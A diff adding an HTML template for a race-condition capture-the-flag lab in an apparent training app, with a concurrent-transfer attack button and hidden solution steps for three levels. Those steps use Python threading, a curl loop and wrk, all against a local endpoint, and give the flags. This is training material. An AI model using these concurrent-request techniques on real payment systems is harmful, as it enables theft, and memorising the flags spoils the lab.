@@ -1,0 +1,261 @@
+{% extends "base.html" %}
+{% block title %}竞态条件 – HackLabs{% endblock %}
+{% block content %}
+<div class="p-6 max-w-3xl mx-auto">
+  {% include '_lab_header.html' %}
+
+  <div class="hl-card mb-4">
+    <h2 class="font-semibold text-sm text-gray-500 dark:text-gray-400 mb-3" data-i18n="race_balances">余额</h2>
+    <div class="flex gap-4 mb-5">
+      <div class="flex-1 rounded-lg p-4 text-center" style="border:1px solid rgba(var(--hl-primary-rgb),.25);background:rgba(var(--hl-primary-rgb),.05)">
+        <div class="text-xs text-gray-400 mb-1" data-i18n="race_alice">Alice</div>
+        <div id="alice-balance" class="text-2xl font-bold font-mono" style="color:var(--hl-primary)">${{ '%.2f' | format(accounts.alice / 100) }}</div>
+      </div>
+      <div class="flex-1 rounded-lg p-4 text-center" style="border:1px solid rgba(var(--hl-primary-rgb),.25);background:rgba(var(--hl-primary-rgb),.05)">
+        <div class="text-xs text-gray-400 mb-1" data-i18n="race_bob">Bob</div>
+        <div id="bob-balance" class="text-2xl font-bold font-mono" style="color:var(--hl-primary)">${{ '%.2f' | format(accounts.bob / 100) }}</div>
+      </div>
+    </div>
+
+    <form id="transfer-form" class="flex gap-2 mb-4">
+      <input type="number" id="transfer-amount" name="amount" value="5" min="1" step="1"
+             class="font-mono text-sm rounded-lg px-3 py-2 flex-1"
+             style="background:var(--bg-input,rgba(255,255,255,.07));border:1px solid rgba(255,255,255,.12);color:inherit"
+             placeholder="金额 ($)">
+      <button type="submit" class="btn-primary" data-i18n="race_transfer_btn">转账 Alice → Bob</button>
+    </form>
+
+    <form method="POST" action="/race/reset" id="reset-form" style="display:inline">
+      <button type="submit" class="text-sm px-4 py-2 rounded-lg transition"
+              style="border:1px solid rgba(255,255,255,.15);background:rgba(255,255,255,.05);cursor:pointer;color:inherit"
+              data-i18n="race_reset_btn">重置</button>
+    </form>
+  </div>
+
+  {% with messages = get_flashed_messages(with_categories=true) %}
+    {% if messages %}{% for category, msg in messages %}
+      <div class="alert-{{ category if category in ['success','warning','error'] else 'success' }} mb-4 text-sm font-mono">{{ msg }}</div>
+    {% endfor %}{% endif %}
+  {% endwith %}
+
+  <div class="hl-card mb-4">
+    <h2 class="font-semibold text-sm mb-3" data-i18n="race_attack_panel">竞态攻击</h2>
+    <p class="text-xs text-gray-400 mb-3" data-i18n="race_attack_desc">同时发送 10 个并发的转账请求。如果 Alice 有 $10.00 且服务器存在竞态条件，Bob 可能最终获得超过 $10.00 的金额。</p>
+    <pre class="text-xs font-mono rounded-lg p-3 mb-3 overflow-x-auto"
+         style="background:rgba(0,0,0,.35);border:1px solid rgba(255,255,255,.08)">async function runRaceAttack() {
+  const reqs = Array.from({length: 10}, () =&gt;
+    fetch('/race/transfer', {
+      method: 'POST',
+      headers: {'Content-Type': 'application/json'},
+      body: JSON.stringify({from: 'alice', to: 'bob', amount: 500})
+    }).then(r =&gt; r.json())
+  );
+  const results = await Promise.all(reqs);
+  return results;
+}</pre>
+    <button id="run-race-btn" class="btn-primary" data-i18n="race_run_btn">执行竞态攻击</button>
+  </div>
+
+  <div class="hl-card mb-4">
+    <h2 class="font-semibold text-sm mb-3" data-i18n="race_log">结果日志</h2>
+    <ul id="result-log" class="font-mono text-xs space-y-1" style="max-height:16rem;overflow-y:auto">
+      <li class="text-gray-500 italic" data-i18n="race_log_empty">暂无转账记录。</li>
+    </ul>
+  </div>
+</div>
+
+<div id="resolution-data" class="hidden">
+  <div class="lang-content" data-lang="es">
+    <h3>简单模式 — 基本竞态条件</h3>
+    <p>服务器未使用锁。多个并发请求可以同时通过余额检查。</p>
+    <ol>
+      <li>观察到 Alice 有 $10.00，Bob 有 $0.00。</li>
+      <li>发送 10 个并发请求：
+        <pre>python3 -c "
+import requests, threading
+def transfer():
+    requests.post('http://localhost:5000/race/transfer',
+        json={'from':'alice','to':'bob','amount':500},
+        headers={'Content-Type':'application/json'})
+threads = [threading.Thread(target=transfer) for _ in range(10)]
+[t.start() for t in threads]
+[t.join() for t in threads]
+"</pre>
+        或点击界面上的“执行竞态攻击”按钮。
+      </li>
+      <li>观察到 Bob 收到了超过 $10.00（Alice 余额变为负数）。竞态条件利用成功。</li>
+      <li>Flag: <code>HL{r4c3_c0nd1t10n_3z}</code></li>
+    </ol>
+
+    <h3>中等模式 — TOCTOU</h3>
+    <p>检查发生在锁之外（检查时间/使用时间）。相同的技术，但可能需要更多尝试次数。</p>
+    <ol>
+      <li>重置余额，并发起 20 个并行请求：
+        <pre>for i in $(seq 1 20); do
+  curl -s -X POST http://localhost:5000/race/transfer \
+    -H 'Content-Type: application/json' \
+    -d '{"from":"alice","to":"bob","amount":500}' &amp;
+done; wait</pre>
+      </li>
+      <li>Flag: <code>HL{t0ct0u_m3d1um}</code></li>
+    </ol>
+
+    <h3>困难模式 — 正确实现的锁</h3>
+    <p>锁已正确实现。需要非常精确的时间控制或大量并发线程。</p>
+    <ol>
+      <li>使用 Burp Turbo Intruder 或 wrk/siege 以 50 个以上的线程进行饱和攻击：
+        <pre># Burp Turbo Intruder: 使用“Send group (parallel)”发送请求组
+# 或使用 wrk：
+wrk -t50 -c50 -d5s -s post.lua http://localhost:5000/race/transfer</pre>
+      </li>
+      <li>post.lua 文件内容：
+        <pre>wrk.method = "POST"
+wrk.headers["Content-Type"] = "application/json"
+wrk.body = '{"from":"alice","to":"bob","amount":500}'</pre>
+      </li>
+      <li>Flag: <code>HL{h4rd_r4c3_pr3c1s10n}</code></li>
+    </ol>
+
+    <h3>工具</h3>
+    <div><span class="tools-badge">curl</span> <span class="tools-badge">Python threading</span> <span class="tools-badge">Burp Turbo Intruder</span> <span class="tools-badge">wrk</span> <span class="tools-badge">siege</span></div>
+  </div>
+  <div class="lang-content" data-lang="en" style="display:none">
+    <h3>简单模式 — 基本竞态条件</h3>
+    <p>服务器未使用锁。多个并发请求可以同时通过余额检查。</p>
+    <ol>
+      <li>观察到 Alice 有 $10.00，Bob 有 $0.00。</li>
+      <li>发送 10 个并发请求：
+        <pre>python3 -c "
+import requests, threading
+def transfer():
+    requests.post('http://localhost:5000/race/transfer',
+        json={'from':'alice','to':'bob','amount':500},
+        headers={'Content-Type':'application/json'})
+threads = [threading.Thread(target=transfer) for _ in range(10)]
+[t.start() for t in threads]
+[t.join() for t in threads]
+"</pre>
+        或点击界面上的“执行竞态攻击”按钮。
+      </li>
+      <li>观察到 Bob 收到了超过 $10.00（Alice 余额变为负数）。竞态条件利用成功。</li>
+      <li>Flag: <code>HL{r4c3_c0nd1t10n_3z}</code></li>
+    </ol>
+
+    <h3>中等模式 — TOCTOU</h3>
+    <p>检查发生在锁之外（检查时间/使用时间）。相同的技术，但可能需要更多尝试次数。</p>
+    <ol>
+      <li>重置余额，并发起 20 个并行请求：
+        <pre>for i in $(seq 1 20); do
+  curl -s -X POST http://localhost:5000/race/transfer \
+    -H 'Content-Type: application/json' \
+    -d '{"from":"alice","to":"bob","amount":500}' &amp;
+done; wait</pre>
+      </li>
+      <li>Flag: <code>HL{t0ct0u_m3d1um}</code></li>
+    </ol>
+
+    <h3>困难模式 — 正确实现的锁</h3>
+    <p>锁已正确实现。需要非常精确的时间控制或大量并发线程。</p>
+    <ol>
+      <li>使用 Burp Turbo Intruder 或 wrk/siege 以 50 个以上的线程进行饱和攻击：
+        <pre># Burp Turbo Intruder: 使用“Send group (parallel)”发送请求组
+# 或使用 wrk：
+wrk -t50 -c50 -d5s -s post.lua http://localhost:5000/race/transfer</pre>
+      </li>
+      <li>post.lua 文件内容：
+        <pre>wrk.method = "POST"
+wrk.headers["Content-Type"] = "application/json"
+wrk.body = '{"from":"alice","to":"bob","amount":500}'</pre>
+      </li>
+      <li>Flag: <code>HL{h4rd_r4c3_pr3c1s10n}</code></li>
+    </ol>
+
+    <h3>工具</h3>
+    <div><span class="tools-badge">curl</span> <span class="tools-badge">Python threading</span> <span class="tools-badge">Burp Turbo Intruder</span> <span class="tools-badge">wrk</span> <span class="tools-badge">siege</span></div>
+  </div>
+</div>
+
+<script>
+// ── 余额自动刷新 ──
+function refreshBalances() {
+  fetch('/race/balance')
+    .then(r => r.json())
+    .then(data => {
+      var a = document.getElementById('alice-balance');
+      var b = document.getElementById('bob-balance');
+      if (a) a.textContent = '$' + (data.alice / 100).toFixed(2);
+      if (b) b.textContent = '$' + (data.bob / 100).toFixed(2);
+    })
+    .catch(function() {});
+}
+setInterval(refreshBalances, 2000);
+
+// ── 单笔转账表单 ──
+var transferForm = document.getElementById('transfer-form');
+if (transferForm) {
+  transferForm.addEventListener('submit', function(e) {
+    e.preventDefault();
+    var amount = (parseFloat(document.getElementById('transfer-amount').value) || 5) * 100;
+    fetch('/race/transfer', {
+      method: 'POST',
+      headers: {'Content-Type': 'application/json'},
+      body: JSON.stringify({from: 'alice', to: 'bob', amount: amount})
+    })
+    .then(r => r.json())
+    .then(data => {
+      logResult(data);
+      refreshBalances();
+    })
+    .catch(function(err) { logResult({error: String(err)}); });
+  });
+}
+
+// ── 重置表单 (AJAX) ──
+var resetForm = document.getElementById('reset-form');
+if (resetForm) {
+  resetForm.addEventListener('submit', function(e) {
+    e.preventDefault();
+    fetch('/race/reset', {method: 'POST', headers: {'Content-Type': 'application/json'}})
+      .then(r => r.json())
+      .then(function() { refreshBalances(); })
+      .catch(function() {});
+  });
+}
+
+// ── 竞态攻击按钮 ──
+async function runRaceAttack() {
+  var amount = (parseFloat((document.getElementById('transfer-amount') || {}).value) || 5) * 100;
+  const reqs = Array.from({length: 10}, () =>
+    fetch('/race/transfer', {
+      method: 'POST',
+      headers: {'Content-Type': 'application/json'},
+      body: JSON.stringify({from: 'alice', to: 'bob', amount: amount})
+    }).then(r => r.json())
+  );
+  const results = await Promise.all(reqs);
+  results.forEach(r => logResult(r));
+  refreshBalances();
+  return results;
+}
+
+var raceBtn = document.getElementById('run-race-btn');
+if (raceBtn) {
+  raceBtn.addEventListener('click', function() {
+    raceBtn.disabled = true;
+    runRaceAttack().finally(function() { raceBtn.disabled = false; });
+  });
+}
+
+// ── 日志辅助函数 ──
+var logEntries = [];
+function logResult(data) {
+  logEntries.unshift(JSON.stringify(data));
+  if (logEntries.length > 10) logEntries = logEntries.slice(0, 10);
+  var ul = document.getElementById('result-log');
+  if (!ul) return;
+  ul.innerHTML = logEntries.map(function(e) {
+    return '<li class="text-gray-300">' + e.replace(/</g, '&lt;') + '</li>';
+  }).join('');
+}
+</script>
+{% endblock %}
